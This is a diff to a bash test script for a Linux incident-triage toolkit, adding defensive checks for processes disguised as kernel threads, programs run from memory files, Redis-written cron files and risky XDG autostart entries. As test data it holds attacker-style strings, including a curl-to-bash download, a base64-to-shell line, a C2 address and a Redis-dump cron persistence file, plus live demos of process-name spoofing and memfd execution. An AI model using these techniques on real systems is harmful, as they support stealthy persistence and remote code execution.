@@ -1,6 +1,8 @@
 #!/usr/bin/env bash
 # TATAR Triage Toolkit - new Linux detections (command lines, cron/systemd targets,
-# ld.so.preload, shell startup files, sudoers).
+# ld.so.preload, shell startup files, sudoers; from 1.18.0 kernel-thread names on
+# ordinary programs, programs run from a memory file, Redis-written files, XDG
+# autostart).
 #
 # The process check runs anywhere: it starts a harmless sleeper whose command
 # line carries a reverse-shell pattern behind a ':' no-op, and a plain sleeper
@@ -46,6 +48,60 @@ check "control run: no command-line finding (collector does not flag itself)" "$
 run process,network,indicators,sessions,users ids-any
 check "every finding id in a run is different" "$(python3 -c 'import json,sys; d=json.load(open(sys.argv[1],encoding="utf-8"))["findings"]; ids=[f["id"] for f in d]; print(1 if len(set(ids))==len(ids) else 0)' "$RUNJSON")"
 
+# --- 1.18.0: pure helpers, lifted from the collector by text ---
+for f in kthread_spoof rdb_header xdg_exec_risk; do
+    FN="$(awk -v f="$f" '$0 ~ "^" f "\\(\\) \\{" { grab = 1 } grab { print } grab && /^\}/ { exit }' "$COLLECTOR")"
+    case "$FN" in *"$f()"*) eval "$FN" ;; *) check "$f is in the collector" 0; continue ;; esac
+done
+ks() { if kthread_spoof "$1" "$2" "$3"; then echo 1; else echo 0; fi; }
+check "kworker name on an ordinary program (parent 1234) is a disguise" "$(ks 'kworker/u8:1' 1234 4321)"
+check "a real kworker (parent kthreadd, PID 2) is not"                 "$([ "$(ks 'kworker/0:1' 2 77)" = 0 ] && echo 1 || echo 0)"
+check "kthreadd itself (PID 2, parent 0) is not"                       "$([ "$(ks kthreadd 0 2)" = 0 ] && echo 1 || echo 0)"
+check "ksoftirqd name with parent 1 is a disguise"                     "$(ks 'ksoftirqd/0' 1 900)"
+check "an ordinary name is never a disguise"                           "$([ "$(ks sshd 1 900)" = 0 ] && echo 1 || echo 0)"
+check "kate (starts with k) is not a kernel thread name"               "$([ "$(ks kate 1500 1600)" = 0 ] && echo 1 || echo 0)"
+printf 'REDIS0009\372\011redis-ver\0056.2.20\n\nssh-ed25519 AAAAC3Nza lab@x\n\n' > "$W/rdb1"
+printf 'ssh-ed25519 AAAAC3Nza lab@x REDIS0009\n' > "$W/rdb2"
+printf 'REDIS' > "$W/rdb3"; : > "$W/rdb4"
+printf 'REDISXXXX junk\n' > "$W/rdb5"
+check "a file that starts with a Redis header is caught"            "$(rdb_header "$W/rdb1" && echo 1 || echo 0)"
+check "the header words later in a line are not"                    "$(rdb_header "$W/rdb2" && echo 0 || echo 1)"
+check "REDIS alone (too short) is not"                              "$(rdb_header "$W/rdb3" && echo 0 || echo 1)"
+check "an empty file is not"                                        "$(rdb_header "$W/rdb4" && echo 0 || echo 1)"
+check "REDIS without the four-digit version is not"                 "$(rdb_header "$W/rdb5" && echo 0 || echo 1)"
+check "a missing file is not"                                       "$(rdb_header "$W/nope" && echo 0 || echo 1)"
+xr() { xdg_exec_risk "$1" || printf none; }
+check "XDG Exec from /tmp"                       "$(case "$(xr '/tmp/.x/run')" in *temporary*) echo 1 ;; *) echo 0 ;; esac)" "$(xr '/tmp/.x/run')"
+check "XDG Exec from a hidden folder in a home"  "$(case "$(xr '/home/u/.bloodnet/bloodnet bot --c2 203.0.113.9:4444')" in *hidden*'(.bloodnet)'*) echo 1 ;; *) echo 0 ;; esac)" "$(xr '/home/u/.bloodnet/bloodnet bot')"
+check "XDG Exec that pipes a download to a shell" "$(case "$(xr "sh -c 'curl -s http://203.0.113.9/a | bash'")" in *download*) echo 1 ;; *) echo 0 ;; esac)"
+check "XDG Exec that decodes base64 for a shell"  "$(case "$(xr 'bash -c "echo aGk= | base64 -d | sh"')" in *download*) echo 1 ;; *) echo 0 ;; esac)"
+check "XDG Exec of a packaged program is quiet"   "$([ "$(xr '/usr/bin/gnome-software --gapplication-service')" = none ] && echo 1 || echo 0)"
+check "XDG Exec under .local/share is quiet"      "$([ "$(xr '/home/u/.local/share/JetBrains/Toolbox/bin/jetbrains-toolbox --minimize')" = none ] && echo 1 || echo 0)"
+check "XDG Exec with env and %U is quiet"         "$([ "$(xr 'env GDK_BACKEND=x11 /opt/discord/Discord %U')" = none ] && echo 1 || echo 0)"
+check "XDG Exec under .config is quiet"           "$([ "$(xr '/home/u/.config/autostart-scripts/sync.sh')" = none ] && echo 1 || echo 0)"
+check "XDG Exec under a Flatpak .var path is quiet" "$([ "$(xr '/home/u/.var/app/com.x/run')" = none ] && echo 1 || echo 0)"
+
+# --- 1.18.0: in a real run (any user) ---
+python3 -c 'import ctypes,time; ctypes.CDLL(None).prctl(15, b"kworker/u8:1", 0, 0, 0); time.sleep(90)' & PIDS="$PIDS $!"; kp=$!
+python3 -c 'import os; fd=os.memfd_create("tatarlab", 0); os.write(fd, open("/bin/sleep","rb").read()); os.execv("/proc/self/fd/%d" % fd, ["tatarlab-memfd", "90"])' & PIDS="$PIDS $!"; mp=$!
+sleep 1
+run process mem
+check "a program named kworker is a High finding" "$(python3 -c 'import json,sys; d=json.load(open(sys.argv[1],encoding="utf-8"))["findings"]; print(1 if any(f["severity"]=="High" and "named like a kernel thread" in f["message"] and "PID "+sys.argv[2] in f["message"] for f in d) else 0)' "$RUNJSON" "$kp")"
+check "a program run from a memory file is a High finding" "$(python3 -c 'import json,sys; d=json.load(open(sys.argv[1],encoding="utf-8"))["findings"]; print(1 if any(f["severity"]=="High" and "memfd, PID "+sys.argv[2] in f["message"] for f in d) else 0)' "$RUNJSON" "$mp")" "$(readlink /proc/$mp/exe 2>&1)"
+check "the memory-file program is not also reported as a deleted binary" "$(python3 -c 'import json,sys; d=json.load(open(sys.argv[1],encoding="utf-8"))["findings"]; print(0 if any("DELETED binary (PID "+sys.argv[2]+")" in f["message"] for f in d) else 1)' "$RUNJSON" "$mp")"
+check "no real kernel thread is reported" "$(python3 -c 'import json,sys; d=json.load(open(sys.argv[1],encoding="utf-8"))["findings"]; print(1 if sum(1 for f in d if "named like a kernel thread" in f["message"])==1 else 0)' "$RUNJSON")"
+for p in $PIDS; do kill -9 "$p" 2>/dev/null; done; PIDS=""
+if [ -n "${HOME:-}" ] && [ -d "$HOME" ] && [ -w "$HOME" ]; then
+    xd="$HOME/.config/autostart"; xmk=0
+    [ -d "$xd" ] || { mkdir -p "$xd" && xmk=1; }
+    printf '[Desktop Entry]\nType=Application\nName=tatar-lab\nExec=/tmp/tatar-lab-xdg --quiet\n' > "$xd/tatar-lab-xdg.desktop"; CLEAN="$CLEAN $xd/tatar-lab-xdg.desktop"
+    run persistence xdg
+    check "XDG autostart entry starting from /tmp is reported" "$([ "$(count 'XDG autostart entry starts a program from a temporary directory')" -ge 1 ] && echo 1 || echo 0)"
+    rm -f "$xd/tatar-lab-xdg.desktop"; [ "$xmk" = 1 ] && rmdir "$xd" 2>/dev/null; CLEAN=""
+    run persistence xdg-ctl
+    check "control run: no XDG finding once the entry is gone" "$([ "$(count 'XDG autostart entry starts a program from a temporary directory')" = 0 ] && echo 1 || echo 0)"
+fi
+
 # --- privileged checks ---
 if [ "$(id -u)" = 0 ] && [ "${TATAR_LAB:-}" = disposable ]; then
     # ld.so.preload
@@ -62,6 +118,11 @@ if [ "$(id -u)" = 0 ] && [ "${TATAR_LAB:-}" = disposable ]; then
     run persistence cron
     check "cron entry running from /tmp is reported" "$([ "$(count 'Cron entry runs a program from a temporary directory')" -ge 1 ] && echo 1 || echo 0)"
     rm -f /etc/cron.d/tatar-lab; CLEAN=""
+    # a cron file written by Redis
+    printf 'REDIS0009\372\011redis-ver\0056.2.20\n\n* * * * * root /tmp/tatar-lab-redis.sh\n\n' > /etc/cron.d/tatar-lab-redis; CLEAN="$CLEAN /etc/cron.d/tatar-lab-redis"
+    run persistence redis
+    check "cron file written by Redis is High" "$([ "$(count 'Cron file was written by Redis')" -ge 1 ] && echo 1 || echo 0)"
+    rm -f /etc/cron.d/tatar-lab-redis; CLEAN=""
     # systemd unit
     printf '[Service]\nExecStart=/tmp/tatar-lab-unit\n' > /etc/systemd/system/tatar-lab.service; CLEAN="$CLEAN /etc/systemd/system/tatar-lab.service"
     run persistence unit
